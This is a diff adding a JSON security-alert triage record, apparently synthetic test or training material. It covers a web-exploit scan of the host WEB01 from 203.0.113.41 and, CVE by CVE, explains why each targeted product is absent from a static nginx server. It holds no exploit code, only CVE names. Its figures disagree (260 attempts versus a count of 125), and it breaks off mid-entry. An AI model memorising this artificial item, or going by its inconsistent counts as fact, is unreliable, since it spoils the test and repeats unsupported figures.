@@ -1,0 +1,2194 @@
+{
+ "alert": {
+  "sensor": "network",
+  "number": 1,
+  "kind": "exploit",
+  "rule": "Attack on a known weakness",
+  "src": "203.0.113.41",
+  "targets": [
+   "10.10.20.10"
+  ],
+  "port": 80,
+  "account": "",
+  "detail": "203.0.113.41 attacked port 80 (web) of WEB01 260 times in 8 s: CVE-2014-6271, CVE-2017-9841, CVE-2020-17530 and 180 others. It is not clear whether one of them worked.",
+  "first_seen": "2027-01-21 06:15:00",
+  "last_seen": "2027-01-21 06:15:08",
+  "times": 125,
+  "changed": 1798303757.982148,
+  "urgent": 2,
+  "worked": false,
+  "weaknesses": [
+   "CVE-2007-3010",
+   "CVE-2010-0738",
+   "CVE-2013-2251",
+   "CVE-2014-0780",
+   "CVE-2014-6271",
+   "CVE-2014-6287",
+   "CVE-2015-1635",
+   "CVE-2016-3088",
+   "CVE-2017-1000486",
+   "CVE-2017-10271",
+   "CVE-2017-12149",
+   "CVE-2017-15944",
+   "CVE-2017-5638",
+   "CVE-2017-7921",
+   "CVE-2017-9791",
+   "CVE-2017-9841",
+   "CVE-2018-1000861",
+   "CVE-2018-11776",
+   "CVE-2018-1273",
+   "CVE-2018-13379",
+   "CVE-2018-14667",
+   "CVE-2018-14933",
+   "CVE-2018-15961",
+   "CVE-2018-19410",
+   "CVE-2018-20062",
+   "CVE-2018-6961",
+   "CVE-2018-7600",
+   "CVE-2019-10068",
+   "CVE-2019-11043",
+   "CVE-2019-11510",
+   "CVE-2019-11580",
+   "CVE-2019-12989",
+   "CVE-2019-15107",
+   "CVE-2019-16057",
+   "CVE-2019-16278",
+   "CVE-2019-16759",
+   "CVE-2019-16920",
+   "CVE-2019-19781",
+   "CVE-2019-2725",
+   "CVE-2019-3396",
+   "CVE-2019-7238",
+   "CVE-2019-7256",
+   "CVE-2019-9082",
+   "CVE-2019-9670",
+   "CVE-2020-10148",
+   "CVE-2020-12641",
+   "CVE-2020-15415",
+   "CVE-2020-15505",
+   "CVE-2020-16846",
+   "CVE-2020-17463",
+   "CVE-2020-17496",
+   "CVE-2020-17530",
+   "CVE-2020-25213",
+   "CVE-2020-29583",
+   "CVE-2020-4427",
+   "CVE-2020-5847",
+   "CVE-2020-5902",
+   "CVE-2020-6207",
+   "CVE-2020-6287",
+   "CVE-2020-7961",
+   "CVE-2020-8515",
+   "CVE-2020-8657",
+   "CVE-2020-9054",
+   "CVE-2021-20090",
+   "CVE-2021-21972",
+   "CVE-2021-21985",
+   "CVE-2021-22005",
+   "CVE-2021-22986",
+   "CVE-2021-26084",
+   "CVE-2021-27561",
+   "CVE-2021-28799",
+   "CVE-2021-3129",
+   "CVE-2021-3199",
+   "CVE-2021-32030",
+   "CVE-2021-33044",
+   "CVE-2021-33045",
+   "CVE-2021-34473",
+   "CVE-2021-35464",
+   "CVE-2021-35587",
+   "CVE-2021-36260",
+   "CVE-2021-37415",
+   "CVE-2021-38647",
+   "CVE-2021-40539",
+   "CVE-2021-40870",
+   "CVE-2021-42013",
+   "CVE-2021-44077",
+   "CVE-2021-44515",
+   "CVE-2021-44529",
+   "CVE-2022-0342",
+   "CVE-2022-1388",
+   "CVE-2022-21587",
+   "CVE-2022-22954",
+   "CVE-2022-23131",
+   "CVE-2022-26134",
+   "CVE-2022-26138",
+   "CVE-2022-26352",
+   "CVE-2022-27593",
+   "CVE-2022-29303",
+   "CVE-2022-29464",
+   "CVE-2022-35405",
+   "CVE-2022-35914",
+   "CVE-2022-37042",
+   "CVE-2022-40684",
+   "CVE-2022-47986",
+   "CVE-2023-1389",
+   "CVE-2023-20198",
+   "CVE-2023-22515",
+   "CVE-2023-22518",
+   "CVE-2023-22527",
+   "CVE-2023-29357",
+   "CVE-2023-34362",
+   "CVE-2023-35078",
+   "CVE-2023-35082",
+   "CVE-2023-36845",
+   "CVE-2023-41265",
+   "CVE-2023-46747",
+   "CVE-2023-47246",
+   "CVE-2024-0012",
+   "CVE-2024-1212",
+   "CVE-2024-12987",
+   "CVE-2024-1709",
+   "CVE-2024-20439",
+   "CVE-2024-23692",
+   "CVE-2024-27198",
+   "CVE-2024-28987",
+   "CVE-2024-3272",
+   "CVE-2024-3273",
+   "CVE-2024-3400",
+   "CVE-2024-38475",
+   "CVE-2024-38856",
+   "CVE-2024-41713",
+   "CVE-2024-4358",
+   "CVE-2024-4577",
+   "CVE-2024-4879",
+   "CVE-2024-5217",
+   "CVE-2024-53704",
+   "CVE-2024-55550",
+   "CVE-2024-56145",
+   "CVE-2024-5910",
+   "CVE-2024-6670",
+   "CVE-2024-7399",
+   "CVE-2024-7593",
+   "CVE-2024-8963",
+   "CVE-2025-0108",
+   "CVE-2025-10035",
+   "CVE-2025-12480",
+   "CVE-2025-14611",
+   "CVE-2025-24893",
+   "CVE-2025-25257",
+   "CVE-2025-2746",
+   "CVE-2025-2747",
+   "CVE-2025-31161",
+   "CVE-2025-3248",
+   "CVE-2025-4632",
+   "CVE-2025-47812",
+   "CVE-2025-49706",
+   "CVE-2025-5086",
+   "CVE-2025-52691",
+   "CVE-2025-53770",
+   "CVE-2025-54236",
+   "CVE-2025-55182",
+   "CVE-2025-5777",
+   "CVE-2025-57819",
+   "CVE-2025-61882",
+   "CVE-2025-6205",
+   "CVE-2025-64446",
+   "CVE-2026-105133",
+   "CVE-2026-10520",
+   "CVE-2026-116606",
+   "CVE-2026-129448",
+   "CVE-2026-20253",
+   "CVE-2026-21589",
+   "CVE-2026-21643",
+   "CVE-2026-23760",
+   "CVE-2026-39808",
+   "CVE-2026-42271",
+   "CVE-2026-48282",
+   "CVE-2026-56291",
+   "CVE-2026-75650",
+   "CVE-2026-8037",
+   "CVE-2026-85706",
+   "CVE-2026-88771",
+   "CVE-2026-9082"
+  ],
+  "unnumbered": [],
+  "techniques": [
+   "T1190"
+  ],
+  "programs": [
+   "nginx/1.30.9"
+  ]
+ },
+ "closed_by": "WEB01",
+ "reasons": [
+  {
+   "source": "CHG-2053",
+   "text": "CHG-2053, approved, Thu 21 Jan 09:00 to 13:00, asked by Harpreet Gill, computers: VULN02, FILES01. VULN02 tries the most common passwords at FILES01, once, to see whether somebody uses one of them.",
+   "problems": [
+    "it was planned for 09:00 to 13:00",
+    "it doesn't mention 203.0.113.41",
+    "it doesn't mention WEB01"
+   ]
+  },
+  {
+   "source": "WEB01",
+   "how": "not there",
+   "text": "WEB01, 10.10.20.10: Our website. nginx on Alpine Linux with finished pages, and nothing else: no PHP, no Java, no database. Anybody on the internet can open it, so strangers look at all its ports every day. That is normal.",
+   "problems": [],
+   "there": [],
+   "covered": {
+    "CVE-2007-3010, Alcatel OmniPCX Enterprise Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Alcatel OmniPCX Enterprise isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2010-0738, Red Hat JBoss Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Red Hat JBoss needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2013-2251, Apache Struts Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "Apache Struts needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2014-0780, InduSoft Web Studio NTWebServer Directory Traversal Vulnerability": {
+     "quote": "",
+     "because": "InduSoft Web Studio isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2014-6271, GNU Bourne-Again Shell (Bash) Arbitrary Code Execution Vulnerability": {
+     "quote": "",
+     "because": "nothing there could call GNU Bourne-Again Shell (Bash)",
+     "covered": true
+    },
+    "CVE-2014-6287, Rejetto HTTP File Server (HFS) Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Rejetto HTTP File Server (HFS) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2015-1635, Microsoft HTTP.sys Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Microsoft HTTP.sys belongs to Windows, and this is Linux",
+     "covered": true
+    },
+    "CVE-2016-3088, Apache ActiveMQ Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "Apache ActiveMQ needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-1000486, Primetek Primefaces Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Primetek Primefaces Application needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-10271, Oracle Corporation WebLogic Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Oracle WebLogic Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-12149, Red Hat JBoss Application Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Red Hat JBoss Application Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-15944, Palo Alto Networks PAN-OS Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Palo Alto Networks PAN-OS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2017-5638, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Apache Struts needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-7921, Hikvision Multiple Products Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "Hikvision Multiple Products isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2017-9791, Apache Struts 1 Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "Apache Struts 1 needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2017-9841, PHPUnit Command Injection Vulnerability": {
+     "quote": "",
+     "because": "PHPUnit needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-1000861, Jenkins Stapler Web Framework Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Jenkins Stapler Web Framework needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-11776, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Apache Struts needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-1273, VMware Tanzu Spring Data Commons Property Binder Vulnerability": {
+     "quote": "",
+     "because": "VMware Tanzu Spring Data Commons needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-13379, Fortinet FortiOS SSL VPN Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Fortinet FortiOS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2018-14667, Red Hat JBoss RichFaces Framework Expression Language Injection Vulnerability": {
+     "quote": "",
+     "because": "Red Hat JBoss RichFaces Framework needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-14933, NUUO NVRmini Devices OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "NUUO NVRmini Devices isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2018-15961, Adobe ColdFusion Unrestricted File Upload Vulnerability": {
+     "quote": "",
+     "because": "Adobe ColdFusion needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-19410, Paessler PRTG Network Monitor Local File Inclusion Vulnerability": {
+     "quote": "",
+     "because": "Paessler PRTG Network Monitor isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2018-20062, ThinkPHP \"noneCms\" Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "ThinkPHP noneCms needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2018-6961, VMware SD-WAN Edge by VeloCloud Command Injection Vulnerability": {
+     "quote": "",
+     "because": "VMware SD-WAN Edge isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2018-7600, Drupal core Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Drupal core needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-10068, Kentico Xperience Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Kentico Xperience isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-11043, PHP FastCGI Process Manager (FPM) Buffer Overflow Vulnerability": {
+     "quote": "",
+     "because": "PHP FastCGI Process Manager (FPM) needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-11510, Ivanti Pulse Connect Secure Arbitrary File Read Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Pulse Connect Secure isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-11580, Atlassian Crowd and Crowd Data Center Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Crowd and Crowd Data Center needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-12989, Citrix SD-WAN and NetScaler SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Citrix SD-WAN and NetScaler isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-15107, Webmin Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Webmin isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-16057, D-Link DNS-320 Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "D-Link DNS-320 Storage Device isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-16278, Nostromo nhttpd Directory Traversal Vulnerability": {
+     "quote": "",
+     "because": "Nostromo nhttpd isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-16759, vBulletin PHP Module Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "vBulletin needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-16920, D-Link Multiple Routers Command Injection Vulnerability": {
+     "quote": "",
+     "because": "D-Link Multiple Routers isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-19781, Citrix ADC, Gateway, and SD-WAN WANOP Appliance Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Citrix Application Delivery Controller (ADC), Gateway, and SD-WAN WANOP Appliance isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-2725, Oracle WebLogic Server, Injection": {
+     "quote": "",
+     "because": "Oracle WebLogic Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-3396, Atlassian Confluence Server and Data Center Server-Side Template Injection Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Server and Data Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-7238, Sonatype Nexus Repository Manager Incorrect Access Control Vulnerability": {
+     "quote": "",
+     "because": "Sonatype Nexus Repository Manager needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-7256, Nice Linear eMerge E3-Series OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Nice Linear eMerge E3-Series isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2019-9082, ThinkPHP Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "ThinkPHP needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2019-9670, Synacor Zimbra Collaboration Suite (ZCS) Improper Restriction of XML External Entity Reference": {
+     "quote": "",
+     "because": "Synacor Zimbra Collaboration Suite (ZCS) needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-10148, SolarWinds Orion Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "SolarWinds Orion isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-12641, Roundcube Webmail Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Roundcube Webmail needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-15415, DrayTek Multiple Vigor Routers OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "DrayTek Multiple Vigor Routers isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-15505, Ivanti MobileIron Multiple Products Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Ivanti MobileIron Multiple Products isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-16846, SaltStack Salt Shell Injection Vulnerability": {
+     "quote": "",
+     "because": "SaltStack Salt isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-17463, Fuel CMS SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Fuel CMS needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-17496, vBulletin PHP Module Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "vBulletin needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-17530, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Apache Struts needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-25213, WordPress File Manager Plugin Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "WordPress File Manager Plugin needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-29583, Zyxel Multiple Products Use of Hard-Coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "Zyxel Multiple Products isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-4427, IBM Data Risk Manager Security Bypass Vulnerability": {
+     "quote": "",
+     "because": "IBM Data Risk Manager isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-5847, Unraid Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Unraid isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-5902, F5 BIG-IP Traffic Management User Interface (TMUI) Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "F5 BIG-IP isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-6207, SAP Solution Manager Missing Authentication for Critical Function Vulnerability": {
+     "quote": "",
+     "because": "SAP Solution Manager isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-6287, SAP NetWeaver Missing Authentication for Critical Function Vulnerability": {
+     "quote": "",
+     "because": "SAP NetWeaver needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-7961, Liferay Portal Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "Liferay Portal needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-8515, Multiple DrayTek Vigor Routers Web Management Page Vulnerability": {
+     "quote": "",
+     "because": "DrayTek Multiple Vigor Routers isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2020-8657, EyesOfNetwork Use of Hard-Coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "EyesOfNetwork needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2020-9054, Zyxel Multiple NAS Devices OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "Zyxel Multiple Network-Attached Storage (NAS) Devices isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-20090, Arcadyan Buffalo Firmware Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Arcadyan Buffalo Firmware isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-21972, VMware vCenter Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "VMware vCenter Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-21985, VMware vCenter Server Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "VMware vCenter Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-22005, VMware vCenter Server File Upload Vulnerability": {
+     "quote": "",
+     "because": "VMware vCenter Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-22986, F5 BIG-IP and BIG-IQ Centralized Management iControl REST Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "F5 BIG-IP and BIG-IQ Centralized Management isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-26084, Atlassian Confluence Server and Data Center Object-Graph Navigation Language (OGNL) Injection Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Server and Data Center needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-27561, Yealink Device Management Server-Side Request Forgery (SSRF) Vulnerability": {
+     "quote": "",
+     "because": "Yealink Device Management isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-28799, QNAP NAS Improper Authorization Vulnerability": {
+     "quote": "",
+     "because": "QNAP Network Attached Storage (NAS) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-3129, Laravel Ignition File Upload Vulnerability": {
+     "quote": "",
+     "because": "Laravel Ignition needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-3199, ONLYOFFICE Docs Server Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "ONLYOFFICE Docs isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-32030, ASUS Routers Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "ASUS Routers isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-33044, Dahua IP Camera Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Dahua IP Camera Firmware isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-33045, Dahua IP Camera Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Dahua IP Camera Firmware isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-34473, Microsoft Exchange Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Microsoft Exchange Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-35464, ForgeRock Access Management (AM) Core Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "ForgeRock Access Management (AM) needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-35587, Oracle Fusion Middleware Unspecified Vulnerability": {
+     "quote": "",
+     "because": "Oracle Fusion Middleware needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-36260, Hikvision Improper Input Validation": {
+     "quote": "",
+     "because": "Hikvision Security cameras web server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-37415, Zoho ManageEngine ServiceDesk Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Zoho ManageEngine ServiceDesk Plus (SDP) needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-38647, Microsoft Open Management Infrastructure (OMI) Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Microsoft Open Management Infrastructure (OMI) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-40539, Zoho ManageEngine ADSelfService Plus Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Zoho ManageEngine needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-40870, Aviatrix Controller Unrestricted Upload of File": {
+     "quote": "",
+     "because": "Aviatrix Controller isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-42013, Apache HTTP Server Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "Apache HTTP Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2021-44077, Zoho ManageEngine ServiceDesk Plus Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Zoho ManageEngine ServiceDesk Plus (SDP) / SupportCenter Plus needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-44515, Zoho Desktop Central Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Zoho Desktop Central needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2021-44529, Ivanti Endpoint Manager Cloud Service Appliance (EPM CSA) Code Injection Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Endpoint Manager Cloud Service Appliance (EPM CSA) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-0342, Zyxel Multiple Firewalls Improper Authentication Vulnerability": {
+     "quote": "",
+     "because": "Zyxel Multiple Firewalls isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-1388, F5 BIG-IP Missing Authentication Vulnerability": {
+     "quote": "",
+     "because": "F5 BIG-IP isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-21587, Oracle E-Business Suite Unspecified Vulnerability": {
+     "quote": "",
+     "because": "Oracle E-Business Suite needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-22954, VMware Workspace ONE Access and Identity Manager Server-Side Template Injection Vulnerability": {
+     "quote": "",
+     "because": "VMware Workspace ONE Access and Identity Manager isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-23131, Zabbix Frontend Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Zabbix Frontend needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-26134, Atlassian Confluence Server and Data Center Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Server/Data Center needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-26138, Atlassian Questions For Confluence App Hard-coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-26352, dotCMS Unrestricted Upload of File Vulnerability": {
+     "quote": "",
+     "because": "dotCMS needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-27593, QNAP Photo Station Externally Controlled Reference Vulnerability": {
+     "quote": "",
+     "because": "QNAP Photo Station isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-29303, SolarView Compact Command Injection Vulnerability": {
+     "quote": "",
+     "because": "SolarView Compact isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-29464, WSO2 Multiple Products Unrestrictive Upload of File Vulnerability": {
+     "quote": "",
+     "because": "WSO2 Multiple Products needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-35405, Zoho ManageEngine Multiple Products Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Zoho ManageEngine needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-35914, Teclib GLPI Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "Teclib GLPI needs PHP, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-37042, Synacor Zimbra Collaboration Suite (ZCS) Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Synacor Zimbra Collaboration Suite (ZCS) needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2022-40684, Fortinet Multiple Products Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Fortinet Multiple Products isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2022-47986, IBM Aspera Faspex Code Execution Vulnerability": {
+     "quote": "",
+     "because": "IBM Aspera Faspex isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-1389, TP-Link Archer AX-21 Command Injection Vulnerability": {
+     "quote": "",
+     "because": "TP-Link Archer AX21 isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-20198, Cisco IOS XE Web UI Privilege Escalation Vulnerability": {
+     "quote": "",
+     "because": "Cisco IOS XE Web UI isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-22515, Atlassian Confluence Data Center and Server Broken Access Control Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Data Center and Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2023-22518, Atlassian Confluence Data Center and Server Improper Authorization Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Data Center and Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2023-22527, Atlassian Confluence Data Center and Server Template Injection Vulnerability": {
+     "quote": "",
+     "because": "Atlassian Confluence Data Center and Server needs Java, and the text says that this isn't there",
+     "covered": true
+    },
+    "CVE-2023-29357, Microsoft SharePoint Server Privilege Escalation Vulnerability": {
+     "quote": "",
+     "because": "Microsoft SharePoint Server isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-34362, Progress MOVEit Transfer SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "Progress MOVEit Transfer isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-35078, Ivanti Endpoint Manager Mobile Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Endpoint Manager Mobile (EPMM) isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-35082, Ivanti Endpoint Manager Mobile (EPMM) and MobileIron Core Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "Ivanti Endpoint Manager Mobile (EPMM) and MobileIron Core isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-36845, Juniper Junos OS EX Series and SRX Series PHP External Variable Modification Vulnerability": {
+     "quote": "",
+     "because": "Juniper Junos OS isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-41265, Qlik Sense HTTP Tunneling Vulnerability": {
+     "quote": "",
+     "because": "Qlik Sense isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
+    "CVE-2023-46747, F5 BIG-IP Configuration Utility Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "F5 BIG-IP Configuration Utility isn't there, because the text names everything that runs on the server",
+     "covered": true
+    },
